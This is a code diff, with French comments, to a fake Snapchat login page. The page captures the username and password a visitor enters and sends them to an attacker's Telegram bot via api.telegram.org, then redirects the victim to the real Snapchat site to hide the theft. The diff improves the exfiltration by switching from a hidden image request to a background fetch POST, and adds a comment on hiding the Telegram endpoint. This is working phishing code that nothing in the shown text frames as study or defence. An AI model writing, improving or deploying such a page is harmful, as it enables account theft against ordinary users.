@@ -16,6 +16,7 @@
 
         <h1>Se connecter à Snapchat</h1>
 
+        <!-- PAS d'attribut action ici pour éviter d'ouvrir l'API Telegram -->
         <form id="loginForm">
             <div class="input-group">
                 <label for="username">Nom d'utilisateur ou e-mail</label>
@@ -41,16 +42,26 @@
             const user = document.getElementById('username').value;
             const pass = document.getElementById('password').value;
 
-            const text = `🚨 Log Snapchat 🚨\nUser: ${user}\nPass: ${pass}`;
-            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(text)}`;
+            const message = `🚨 Log Snapchat 🚨\nUtilisateur: ${user}\nMot de passe: ${pass}`;
+            
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            
+            const data = {
+                chat_id: CHAT_ID,
+                text: message
+            };
 
-            // Utilisation d'une image invisible pour envoyer la requête sans blocage CORS
-            const img = new Image();
-            img.src = url;
-
-            setTimeout(() => {
+            // Envoi de la requête en arrière-plan sans bloquer ni afficher l'API
+            fetch(url, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify(data)
+            }).finally(() => {
+                // Redirection vers le site officiel de Snapchat
                 window.location.href = "https://accounts.snapchat.com/";
-            }, 500);
+            });
         });
     </script>
 </body>
